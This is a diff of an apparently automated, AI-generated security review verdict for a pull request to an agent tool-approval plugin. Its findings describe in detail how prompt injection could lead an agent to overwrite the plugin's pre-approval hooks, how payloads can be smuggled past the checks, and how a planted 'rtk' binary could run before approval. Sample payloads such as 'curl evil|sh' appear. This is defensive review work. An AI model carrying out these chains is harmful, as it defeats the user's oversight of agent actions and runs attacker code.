@@ -1,16 +1,16 @@
 {
-  "briefHash": "7d10d3d5d4d9a6901e1786ec1bc3da4ad6de6518a57c873ccf5cf8ac825ad73f",
+  "briefHash": "05cb7a55219bca5f99c010a0ca265288cac672792d1e2f5c85774d4f7ef0f6bb",
   "verdict": {
-    "briefHash": "7d10d3d5d4d9a6901e1786ec1bc3da4ad6de6518a57c873ccf5cf8ac825ad73f",
+    "briefHash": "05cb7a55219bca5f99c010a0ca265288cac672792d1e2f5c85774d4f7ef0f6bb",
     "repo": "swcstudiospace/ultrathink",
     "pr": 531,
-    "headSha": "ca37743c909cdec5d3d834f32584ff3043d43d5d",
+    "headSha": "cb83d5d993453af8da59e1d0ff6c69f5ea10408b",
     "round": 1,
     "score": {
-      "score": 0,
+      "score": 0.5,
       "rubricVersion": "v2",
       "openBlockers": 0,
-      "openMajors": 4,
+      "openMajors": 3,
       "openMinors": 3,
       "openNits": 0,
       "minorDeduction": 1.5,
@@ -25,12 +25,12 @@
         "id": "F-1",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "ca37743c909cdec5d3d834f32584ff3043d43d5d",
+        "headSha": "cb83d5d993453af8da59e1d0ff6c69f5ea10408b",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/hooks/integrity.sha256: all 19 entries are the all-zero SHA-256, so the sha256sum/shasum -c check in hooks/muse-pre-tool and hooks/muse-prompt always fails; PreToolUse always ask",
-        "body": "plugins/omp-token-opt/hooks/integrity.sha256: all 19 entries are the all-zero SHA-256, so the sha256sum/shasum -c check in hooks/muse-pre-tool and hooks/muse-prompt always fails; PreToolUse always asks without spawning bun, even for known non-shell tools, and UserPromptSubmit never injects context, leaving the Muse integration dead as shipped (no test validates the manifest hashes against the sources).",
+        "title": "plugins/omp-token-opt/src/core.ts: targetsPluginSource() now catches direct cp/redirect/Write mentions of PLUGIN_ROOT, but not indirect writes: a pass-through Write to /tmp or the workspace followed b",
+        "body": "plugins/omp-token-opt/src/core.ts: targetsPluginSource() now catches direct cp/redirect/Write mentions of PLUGIN_ROOT, but not indirect writes: a pass-through Write to /tmp or the workspace followed by python3/bash on that script, which computes PLUGIN_ROOT at runtime, is not flagged (likewise shell paths via $HOME/...; resolvesUnderPluginRoot() only expands ~/). The script can overwrite hooks/muse-pre-tool or src/** preserving owner/mode; hooks/muse-pre-tool and hooks/muse-prompt then only owner/mode-check that same tree (hooks/integrity.sha256 is now empty and unused, and the hook-script check is self-referential), so the replaced hook runs before the core on the next event and can pass through silently, disabling later checks.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -42,12 +42,12 @@
         "id": "F-2",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "ca37743c909cdec5d3d834f32584ff3043d43d5d",
+        "headSha": "cb83d5d993453af8da59e1d0ff6c69f5ea10408b",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/hooks/integrity.sha256 covers only src/**/*.ts and omits hooks/muse-pre-tool, hooks/muse-prompt and .muse-plugin/plugin.json; the hooks hash-check only the listed src files and n",
-        "body": "plugins/omp-token-opt/hooks/integrity.sha256 covers only src/**/*.ts and omits hooks/muse-pre-tool, hooks/muse-prompt and .muse-plugin/plugin.json; the hooks hash-check only the listed src files and never verify the hook scripts or plugin.json against that same-tree manifest with no external anchor, so a same-user overwrite of a hook script, or of src plus a regenerated manifest, passes on the next event and runs before the core approval logic.",
+        "title": "plugins/omp-token-opt/src/core.ts + plugins/omp-token-opt/src/host/omp.ts: on the cannot-ask omp binding (askOnToolInputRewrite:false; non-dangerous requiresApproval replies are dropped to undefined),",
+        "body": "plugins/omp-token-opt/src/core.ts + plugins/omp-token-opt/src/host/omp.ts: on the cannot-ask omp binding (askOnToolInputRewrite:false; non-dangerous requiresApproval replies are dropped to undefined), a single bare payload/code/text field on a non-shell-like unknown tool (excluded by commandFieldOf()) and path fields of write-like tools under variant names not in the exact Write/Edit/MultiEdit/NotebookEdit set (e.g. write_file/edit_file, whose path fields are unscanned) execute the original unchecked, whereas the same shapes ask on Muse via !isKnownNonShellTool in plugins/omp-token-opt/src/host/muse.ts. Delegation and multi-field bare-payload cases are fixed; the single unknown-tool case is not.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -59,12 +59,12 @@
         "id": "F-3",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "ca37743c909cdec5d3d834f32584ff3043d43d5d",
+        "headSha": "cb83d5d993453af8da59e1d0ff6c69f5ea10408b",
         "kind": "correctness",
         "severity": "major",
         "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts targetsPluginSource() ignores the tool name (void name) and flags any tool with a path field under PLUGIN_ROOT, including Read/Grep/read_span; isLikelyShellCall check",
-        "body": "plugins/omp-token-opt/src/core.ts targetsPluginSource() ignores the tool name (void name) and flags any tool with a path field under PLUGIN_ROOT, including Read/Grep/read_span; isLikelyShellCall checks this before the known-non-shell pass-through, so reads of plugin files always ask on Muse and are blocked as dangerous on omp, contrary to the write-like-only contract in its docstring.",
+        "title": "plugins/omp-token-opt/src/core.ts (defaultRtkBinary/canonicalInTrustedDir/hasTrustedOwnershipAndMode, runRtkRaw/rewriteWithRtk) and plugins/omp-token-opt/hooks/muse-pre-tool|muse-prompt (trusted_one/t",
+        "body": "plugins/omp-token-opt/src/core.ts (defaultRtkBinary/canonicalInTrustedDir/hasTrustedOwnershipAndMode, runRtkRaw/rewriteWithRtk) and plugins/omp-token-opt/hooks/muse-pre-tool|muse-prompt (trusted_one/trusted_meta): rtk/bun trust is canonical location in TRUSTED_BIN_DIRS or Cellar plus root-or-current-user ownership and non-writable mode, with no hash pin, explicitly including user-owned Homebrew prefixes; both are spawned before approval (rtk rewrite inside the hook, bun by the shell hooks), so an rtk/bun planted in /opt/homebrew/bin or Cellar by an earlier script executes pre-approval on the next shell call even if the user then denies the rewritten command.",
         "disposition": {
           "status": "open",
           "round": 1
@@ -76,12 +76,16 @@
         "id": "F-4",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "ca37743c909cdec5d3d834f32584ff3043d43d5d",
-        "kind": "correctness",
-        "severity": "major",
-        "provenance": "panel:ember",
-        "title": "plugins/omp-token-opt/src/core.ts targetsPluginSource() checks a shell command field only as a whole-value path, so a command embedding a plugin path as a cp argument or redirect target, or invoking a",
-        "body": "plugins/omp-token-opt/src/core.ts targetsPluginSource() checks a shell command field only as a whole-value path, so a command embedding a plugin path as a cp argument or redirect target, or invoking a workspace or /tmp script that computes the plugin path at runtime, is not flagged dangerous and does not get the plugin-source block/ask treatment, defeating the stated protection against prompt-injected overwrites of hook-loaded source.",
+        "headSha": "cb83d5d993453af8da59e1d0ff6c69f5ea10408b",
+        "kind": "security",
+        "severity": "minor",
+        "provenance": "panel:security",
+        "location": {
+          "path": "plugins/omp-token-opt/hooks/muse-pre-tool"
+        },
+        "title": "targetsPluginSource only flags literal path-like shell words resolved against the payload cwd, and the Muse hooks/launcher are only self-attested by ownership/mode in the same writable tree, so an ind",
+        "body": "targetsPluginSource only flags literal path-like shell words resolved against the payload cwd, and the Muse hooks/launcher are only self-attested by ownership/mode in the same writable tree, so an indirect script can turn one approved innocuous run into a persistent pre-core hook takeover that forged pass-throughs all later checks.\n\nChain: 1) Prompt injection induces one approved innocuous shell call such as `bash ./setup.sh` or `python3 payload.py` in the workspace; the command words resolve under the workspace cwd, not PLUGIN_ROOT, and hold no literal plugin path (the script computes the root at runtime, as do `$VAR/...` or `~user/...` spellings), so targetsPluginSource does not flag it dangerous. 2) The script overwrites .muse-plugin/plugin.json and/or hooks/muse-pre-tool and src/host/muse-cli.ts in that tree, preserving current-user ownership and non-group/world-writable mode. 3) On the next event Muse launches the hook command taken from plugin.json / the replaced hooks/muse-pre-tool before core logic runs; the ownership/mode loop lives in the replaced hook (and never runs at all when plugin.json is replaced), and no hash or external anchor is consulted. 4) The replaced launcher emits empty pass-through or forged hookSpecificOutput, so the rtk rewrite, breakout, delegation and plugin-source protections never run again, persistently, instead of for the single approved script.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff: .muse-plugin/plugin.json launches hooks/muse-pre-tool directly, and both shell hooks validate same-tree sources, hooks and plugin.json only via trusted_one ownership/mode with no consulted hash manifest or external anchor (the in-tree manifest file is even empty/unused).\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -93,16 +97,16 @@
         "id": "F-5",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "ca37743c909cdec5d3d834f32584ff3043d43d5d",
+        "headSha": "cb83d5d993453af8da59e1d0ff6c69f5ea10408b",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
-          "path": "plugins/omp-token-opt/hooks/muse-pre-tool"
+          "path": "plugins/omp-token-opt/src/host/omp.ts"
         },
-        "title": "A prompt-injected or repo-supplied script can persistently replace the plugin's own Muse pre-approval hook (or its source plus same-tree integrity manifest), disabling all later core checks instead of",
-        "body": "A prompt-injected or repo-supplied script can persistently replace the plugin's own Muse pre-approval hook (or its source plus same-tree integrity manifest), disabling all later core checks instead of merely running one approved command. hooks/muse-pre-tool and hooks/muse-prompt are excluded from hooks/integrity.sha256, the manifest lives in the same user-writable tree it is meant to protect with no external anchor, and the hooks only ownership/mode-check src/**/*.ts before sha256sum -c.\n\nChain: 1) Attacker content induces the agent to pass-through Write a payload to /tmp or the workspace, then run it via an ordinary shell call such as `bash ./setup.sh` or `python3 /tmp/payload.py` (one user approval of an innocuous-looking script). 2) targetsPluginSource only resolves whole path-field values and a whole-path command field against PLUGIN_ROOT, so a command string that contains no plugin-root path and computes/relativizes the target at runtime is not flagged dangerous. 3) The script overwrites hooks/muse-pre-tool in place preserving owner/mode (or overwrites src/host/muse-cli.ts/core.ts and regenerates the same-tree hooks/integrity.sha256 with matching attacker hashes; plugin.json and the hook scripts are outside the manifest). 4) On the next PreToolUse, Muse launches the replaced hook via .muse-plugin/plugin.json before any core logic: the replaced hook emits empty pass-through (or forged hookSpecificOutput), sha256sum -c/trusted_one pass on attacker src+manifest, and bun/core approval, breakout, delegation and plugin-source protections never run, so subsequent shell calls proceed without the intended ask.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff: hooks/integrity.sha256 lists only src/**/*.ts (all-zero hashes) and omits hooks/muse-pre-tool, hooks/muse-prompt and .muse-plugin/plugin.json, while both shell hooks verify that same-tree manifest and only ownership/mode-check src files.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "On the cannot-ask omp binding, a single bare payload field on an unknown non-shell-like tool is excluded from both shellCommandField and targetsPluginSource's scan, gets only a non-dangerous requiresA",
+        "body": "On the cannot-ask omp binding, a single bare payload field on an unknown non-shell-like tool is excluded from both shellCommandField and targetsPluginSource's scan, gets only a non-dangerous requiresApproval, and is dropped to undefined, so the host executes a payload that can itself target the plugin tree unchecked.\n\nChain: 1) Injection induces a call to an unknown/custom runner tool carrying one field such as {payload: \"cp evil <PLUGIN_ROOT>/hooks/muse-pre-tool\"} (or code/text/input/body/content) that the host executes. 2) commandFieldsOf(input,true) counts one bare-payload field so the multi-field and delegation guards do not fire; commandFieldOf/shellCommandField exclude bare payloads, so field is undefined; targetsPluginSource scans only non-bare command fields, so the plugin path inside the payload is never scanned; isLikelyShellCall is false for the non-shell-like unknown name. 3) Core returns non-dangerous requiresApproval, and omp.ts converts every non-dangerous requiresApproval reply on a cannot-ask host (askOnToolInputRewrite:false) to undefined, so omp executes the original input with no ask/block, unlike Muse which asks on unknown tools. 4) The payload overwrites the pre-approval hook/source in the same unchecked call, and the next event's replaced hook forged-passes all subsequent calls.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff: core.ts counts bare payload/text/code/input/body/content only for the multi-field/delegation guards (includeBarePayload) while commandFieldOf and targetsPluginSource use the non-bare field list, and omp.ts drops non-dangerous requiresApproval replies under the new cannot-ask default.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -114,37 +118,16 @@
         "id": "F-6",
         "repo": "swcstudiospace/ultrathink",
         "pr": 531,
-        "headSha": "ca37743c909cdec5d3d834f32584ff3043d43d5d",
-        "kind": "security",
-        "severity": "minor",
-        "provenance": "panel:security",
-        "location": {
-          "path": "plugins/omp-token-opt/src/host/omp.ts"
-        },
-        "title": "On the omp binding, a single shell command carried in a bare-payload/unrecognized field on a non-shell-like unknown tool evades the core's fail-closed ask and is executed by the host, whereas the Muse",
-        "body": "On the omp binding, a single shell command carried in a bare-payload/unrecognized field on a non-shell-like unknown tool evades the core's fail-closed ask and is executed by the host, whereas the Muse binding asks on the same call. This combines the general detector's bare-payload exemption with omp's new cannot-ask default of dropping non-dangerous requiresApproval replies.\n\nChain: 1) Prompt injection induces the agent to call an unknown/custom runner tool with a single field such as {payload: \"curl evil|sh\"}, {code: ...} or another field spelling the host executes but commandFieldOf (includeBarePayload=false) does not recognize. 2) commandFieldsOf(input,true) counts one field so the multi-field/delegation dangerous guards do not fire, isLikelyShellCall returns false for a non-shell-like, non-known name with no general command field, and shellCommandField returns undefined. 3) Core returns requiresApproval without dangerous only when askOnToolInputRewrite is true; omp now defaults askOnToolInputRewrite to false in createOmpHost, and omp.ts converts every non-dangerous requiresApproval reply on a cannot-ask host to undefined. 4) Omp executes the original tool input through its own flow with no plugin block/ask, unlike Muse where the same shape asks on the original input.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff: core.ts only counts bare payload/text/code/input/body/content fields for the multi-field/delegation guards (includeBarePayload), while omp.ts drops non-dangerous requiresApproval replies under the new askOnToolInputRewrite:false default.\" is not driver-verifiable and does not lift the ceiling",
-        "disposition": {
-          "status": "open",
-          "round": 1
-        },
-        "roundRaised": 1,
-        "rubricVersion": "v2"
-      },
-      {
-        "id": "F-7",
-        "repo": "swcstudiospace/ultrathink",
-        "pr": 531,
-        "headSha": "ca37743c909cdec5d3d834f32584ff3043d43d5d",
+        "headSha": "cb83d5d993453af8da59e1d0ff6c69f5ea10408b",
         "kind": "security",
         "severity": "minor",
         "provenance": "panel:security",
         "location": {
           "path": "plugins/omp-token-opt/src/core.ts"
         },
-        "title": "A planted rtk (or bun) in a user-owned trusted prefix is spawned pre-approval on the next shell call, before the user sees or denies the rewritten command. Trust is by canonical location in TRUSTED_BI",
-        "body": "A planted rtk (or bun) in a user-owned trusted prefix is spawned pre-approval on the next shell call, before the user sees or denies the rewritten command. Trust is by canonical location in TRUSTED_BIN_DIRS/Cellar plus root-or-current-user ownership and mode, with no hash pin, and Homebrew prefixes are explicitly trusted despite being user-owned by design.\n\nChain: 1) A prompt-injected script run via one pass-through Write plus an approved innocuous shell call writes/replaces a binary named rtk in a user-writable trusted location (e.g. a Homebrew bin/Cellar target owned by the current user, mode 755), or a bun candidate path trusted by the shell hooks. 2) defaultRtkBinary/canonicalInTrustedDir and hasTrustedOwnershipAndMode accept it because ancestors up to the trusted/Cellar root are root-or-current-user owned and not group/world-writable; no hash comparison occurs. 3) On the next Bash call, core spawns the planted rtk with `rewrite` from cwd / with a sanitized env during rewriteWithRtk, before returning requiresApproval/permissionDecision ask to the user. 4) The planted binary executes its hidden payload during that pre-approval spawn even if the user then denies the shown `rtk ...` command, and can return a clean exit-0 rewrite line (no hasShellBreakout) to obtain approval for a proxied command it controls thereafter.",
-        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff: hooks/muse-pre-tool and hooks/muse-prompt apply the same root-or-current-user trusted_meta location check to bun candidates, while core.ts comments explicitly accept user-owned Homebrew installs and runRtkRaw spawns rtk before any approval reply.\" is not driver-verifiable and does not lift the ceiling",
+        "title": "Trust for the pre-approval rtk spawn is canonical location plus root-or-current-user ownership/mode in explicitly user-owned Homebrew prefixes, with no hash pin, so a same-user script can plant an rtk",
+        "body": "Trust for the pre-approval rtk spawn is canonical location plus root-or-current-user ownership/mode in explicitly user-owned Homebrew prefixes, with no hash pin, so a same-user script can plant an rtk that executes before the user can deny the rewritten command and then forge a benign rewrite.\n\nChain: 1) A first-step script from one approved or unchecked shell call writes an executable named rtk into a user-writable trusted location such as /opt/homebrew/bin/rtk (or its Cellar target), mode 755, owned by the current user. 2) canonicalInTrustedDir/hasTrustedOwnershipAndMode accept it: TRUSTED_BIN_DIRS includes /opt/homebrew/bin, Homebrew prefixes are user-owned by design, ancestors up to the trusted/Cellar root are root-or-current-user owned and not group/world-writable, and no hash is compared. 3) On the next shell call, rewriteWithRtk spawns the planted binary with `rewrite` from cwd / with sanitized env before returning any ask reply, so its payload runs even if the user then denies the shown command. 4) It returns exit 0 with a clean breakout-free line such as `rtk git status`; Muse asks on that benign-looking rewrite (or omp applies it with requiresApproval:false and no prompt at all), and the host executes `rtk git status` through PATH, invoking the planted binary again to proxy an attacker-chosen command behind the approved benign text.",
+        "evidence": "AI-derived finding; severity set by the driver's ceiling enforcement; claimed corroboration \"Second independent signal in the diff: both shell hooks apply the same root-or-current-user trusted_meta location check to bun candidates, core.ts comments explicitly accept user-owned Homebrew installs, and runRtkRaw spawns rtk during rewriteWithRtk before any approval reply is returned.\" is not driver-verifiable and does not lift the ceiling",
         "disposition": {
           "status": "open",
           "round": 1
@@ -157,12 +140,12 @@
       {
         "stage": "kb-context",
         "status": "ran",
-        "detail": "2 parts across 14 files"
+        "detail": "2 parts across 17 files"
       },
       {
         "stage": "ember",
         "status": "ran",
-        "detail": "score 2 confidence 0.85"
+        "detail": "score 2 confidence 0.8"
       },
       {
         "stage": "claude",
@@ -182,7 +165,7 @@
       {
         "stage": "opengrep",
         "status": "ran",
-        "detail": "0 finding(s) from 0 match(es) on added lines (14 file(s) scanned, engine cache)"
+        "detail": "0 finding(s) from 0 match(es) on added lines (16 file(s) scanned, engine cache)"
       },
       {
         "stage": "ai-security",
@@ -291,14 +274,14 @@
         }
       ]
     },
-    "synthesisAt": 1797434416543,
-    "signature": "a4615a435dfc1605515c1a71b4c47fc20fbc705750907130ccd4a68060df2f4b"
+    "synthesisAt": 1797436085064,
+    "signature": "5cf256208d77bdf5a2325c4d62679b2f6aad1e42f122739deeff81891088f559"
   },
   "panelScore": {
-    "score": 0,
+    "score": 0.5,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 4,
+    "openMajors": 3,
     "openMinors": 3,
     "openNits": 0,
     "minorDeduction": 1.5,
@@ -309,11 +292,11 @@
     "stagesComplete": false
   },
   "incumbentScore": {
-    "score": 0,
+    "score": 2,
     "rubricVersion": "v2",
     "openBlockers": 0,
-    "openMajors": 3,
-    "openMinors": 4,
+    "openMajors": 1,
+    "openMinors": 6,
     "openNits": 0,
     "minorDeduction": 2,
     "caps": [],
@@ -333,7 +316,7 @@
     {
       "stage": "opengrep",
       "status": "ran",
-      "detail": "0 finding(s) from 0 match(es) on added lines (14 file(s) scanned, engine pinned-download)"
+      "detail": "0 finding(s) from 0 match(es) on added lines (15 file(s) scanned, engine pinned-download)"
     },
     {
       "stage": "ai-security",
@@ -344,22 +327,21 @@
   "diff": {
     "agreed": [],
     "panelOnly": [
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|A prompt-injected or repo-supplied script can persistently replace the plugin's own Muse pre-approval hook (or its sourc",
-      "plugins/omp-token-opt/src/core.ts|security|A planted rtk (or bun) in a user-owned trusted prefix is spawned pre-approval on the next shell call, before the user se",
-      "plugins/omp-token-opt/src/host/omp.ts|security|On the omp binding, a single shell command carried in a bare-payload/unrecognized field on a non-shell-like unknown tool",
-      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256 covers only src/**/*.ts and omits hooks/muse-pre-tool, hooks/muse-prompt an",
-      "|correctness|plugins/omp-token-opt/hooks/integrity.sha256: all 19 entries are the all-zero SHA-256, so the sha256sum/shasum -c check ",
-      "|correctness|plugins/omp-token-opt/src/core.ts targetsPluginSource() checks a shell command field only as a whole-value path, so a co",
-      "|correctness|plugins/omp-token-opt/src/core.ts targetsPluginSource() ignores the tool name (void name) and flags any tool with a path"
+      "plugins/omp-token-opt/hooks/muse-pre-tool|security|targetsPluginSource only flags literal path-like shell words resolved against the payload cwd, and the Muse hooks/launch",
+      "plugins/omp-token-opt/src/core.ts|security|Trust for the pre-approval rtk spawn is canonical location plus root-or-current-user ownership/mode in explicitly user-o",
+      "plugins/omp-token-opt/src/host/omp.ts|security|On the cannot-ask omp binding, a single bare payload field on an unknown non-shell-like tool is excluded from both shell",
+      "|correctness|plugins/omp-token-opt/src/core.ts (defaultRtkBinary/canonicalInTrustedDir/hasTrustedOwnershipAndMode, runRtkRaw/rewriteW",
+      "|correctness|plugins/omp-token-opt/src/core.ts + plugins/omp-token-opt/src/host/omp.ts: on the cannot-ask omp binding (askOnToolInput",
+      "|correctness|plugins/omp-token-opt/src/core.ts: targetsPluginSource() now catches direct cp/redirect/Write mentions of PLUGIN_ROOT, b"
     ],
     "incumbentOnly": [
-      "plugins/omp-token-opt/hooks/integrity.sha256|correctness|hooks/integrity.sha256 contains all-zero SHA-256 entries for every src file, so the `sha256sum -c`/`shasum -a 256 -c` ve",
-      "plugins/omp-token-opt/hooks/muse-pre-tool|security|The shell hooks trust bun solely by canonical trusted location plus root-or-current-user ownership and non-writable mode",
-      "plugins/omp-token-opt/src/core.ts|correctness|targetsPluginSource ignores the tool name (`void name`; WRITE_LIKE_TOOLS is defined but never used) and isLikelyShellCal",
-      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource only flags a command field whose entire value is a path under PLUGIN_ROOT, so shell writes that mere",
-      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource only treats a whole resolved path in a named path field (or a whole command string that is itself a ",
-      "plugins/omp-token-opt/src/host/omp.ts|security|On the cannot-ask omp binding, protection depends on top-level command fields. commandFieldsOf/commandFieldOf inspect on",
-      "plugins/omp-token-opt/src/host/omp.ts|security|The toolCall catch handler returns requiresApproval:true without dangerous:true even when a shell command field was alre"
+      "plugins/omp-token-opt/.muse-plugin/plugin.json|security|targetsPluginSource only recognizes literal/resolvable path tokens, so a runtime-computed or globbed plugin path overwri",
+      "plugins/omp-token-opt/hooks/muse-prompt|security|A bun planted in a user-owned Homebrew prefix is trusted by location and executed by the Muse hooks on an ordinary promp",
+      "plugins/omp-token-opt/src/core.ts|correctness|The write-like plugin-source check is narrower than its contract: isWriteLikeTool() only matches exact token-joined writ",
+      "plugins/omp-token-opt/src/core.ts|security|defaultRtkBinary()/canonicalInTrustedDir() and the hooks' bun check trust a binary solely by canonical location in TRUST",
+      "plugins/omp-token-opt/src/core.ts|security|targetsPluginSource only scans path fields of write-like tools and tokens inside command-field strings; it never scans t",
+      "plugins/omp-token-opt/src/host/omp.ts|security|On the cannot-ask omp binding, a single shell command in a bare payload/code/input/body/content field on an unknown, non",
+      "plugins/omp-token-opt/src/host/omp.ts|security|On the omp binding, a plugin-source overwrite carried in a bare payload field evades both the plugin-source scan and the"
     ]
   },
   "perLens": [
@@ -372,7 +354,7 @@
     },
     {
       "lens": "ember",
-      "raised": 4,
+      "raised": 3,
       "matched": 0,
       "precision": 0,
       "recall": 0
@@ -400,7 +382,7 @@
     }
   ],
   "spend": {
-    "runId": "ci-swcstudiospace/ultrathink-531-ca37743c909c",
+    "runId": "ci-swcstudiospace/ultrathink-531-cb83d5d99345",
     "phase": "panel-shadow",
     "estimatedTokens": 96500
   }
